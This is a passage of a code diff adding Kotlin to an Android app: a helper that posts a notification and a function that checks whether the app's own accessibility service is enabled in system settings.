+        val notification = NotificationCompat.Builder(this, CHANNEL_ID)
+            .setContentTitle(title)
+            .setContentText(message)
+            .setSmallIcon(R.drawable.ic_service)
+            .setAutoCancel(true)
+            .build()
+
+        manager.notify((System.currentTimeMillis() % 10000).toInt(), notification)
+    }
+
+    private fun isAccessibilityEnabled(): Boolean {
+        val expectedService = "$packageName/${MyAccessService::class.java.canonicalName}"
+        val enabledServices = Settings.Secure.getString(
+            contentResolver,
+            Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
+        )
+        val accessibilityEnabled = try {
+            Settings.Secure.getInt(contentResolver, Settings.Secure.ACCESSIBILITY_ENABLED) == 1
+        } catch (e: Settings.SettingNotFoundException) {
+            false
+        }
+        val isServiceEnabled = enabledServices?.split(":")?.any {
+            it.equals(expectedService, ignoreCase = true)
+        } == true
+        return accessibilityEnabled && isServiceEnabled
+    }
+}
